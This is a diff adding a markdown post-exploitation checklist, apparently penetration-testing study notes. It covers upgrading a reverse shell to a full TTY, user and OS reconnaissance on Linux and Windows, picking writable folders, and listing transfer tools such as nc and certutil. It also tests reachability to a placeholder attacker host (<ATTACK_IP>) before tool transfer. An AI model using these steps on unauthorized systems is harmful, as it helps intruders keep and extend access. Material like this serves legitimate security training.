@@ -1,3 +1,89 @@
+# Post-Initial Access Checklist (Before File Transfer)
+
+## 1. Stabilize Your Shell (Do Not Lose Access)
+* **How to Use:** Basic reverse shells break easily if you press `Ctrl+C` or run interactive tools. Upgrade it first.
+
+**Linux (Spawn Full TTY):**
+```bash
+python3 -c 'import pty; pty.spawn("/bin/bash")'
+```
+
+---
+
+## 2. Check Who & Where You Are (Situational Awareness)
+* **How to Use:** Find out your current user privileges, machine name, and current directory.
+
+**Linux:**
+```bash
+whoami && id && hostname && pwd
+```
+
+**Windows:**
+```cmd
+whoami /all & hostname & cd
+```
+
+---
+
+## 3. Check OS & Architecture (32-bit vs 64-bit)
+* **How to Use:** Check the exact OS version and architecture so you upload the matching binary (`x64` vs `x86`).
+
+**Linux:**
+```bash
+uname -a && cat /etc/os-release
+```
+
+**Windows:**
+```cmd
+systeminfo | findstr /B /C:"OS Name" /C:"OS Version" /C:"System Type"
+```
+
+---
+
+## 4. Find a Writable Folder (Where to Save Tools)
+* **How to Use:** Most system folders block file creation. Move into a public temp folder before downloading anything.
+
+**Linux (Move to `/tmp` or `/dev/shm`):**
+```bash
+cd /tmp
+```
+
+**Windows (Move to `Public` or `Temp`):**
+```cmd
+cd C:\Users\Public
+```
+
+---
+
+## 5. Check Available Transfer Tools on Target
+* **How to Use:** Check which built-in tools exist on the target to choose the easiest transfer method.
+
+**Linux:**
+```bash
+which wget curl python3 nc scp base64
+```
+
+**Windows:**
+```cmd
+where powershell certutil curl bitsadmin ftp
+```
+
+---
+
+## 6. Test Outbound Connection to Your Kali Machine
+* **How to Use:** Start a listener (`python3 -m http.server 80`) or `tcpdump` on Kali, then test if the target can reach your IP. If blocked, use **Base64 Copy-Paste**.
+
+**Linux (Test HTTP Reachability):**
+```bash
+curl -I http://<ATTACK_IP>
+```
+
+**Windows (Test HTTP Reachability):**
+```powershell
+iwr http://<ATTACK_IP> -UseBasicParsing
+```
+
+
 
 # Linux File Transfer Methods
 
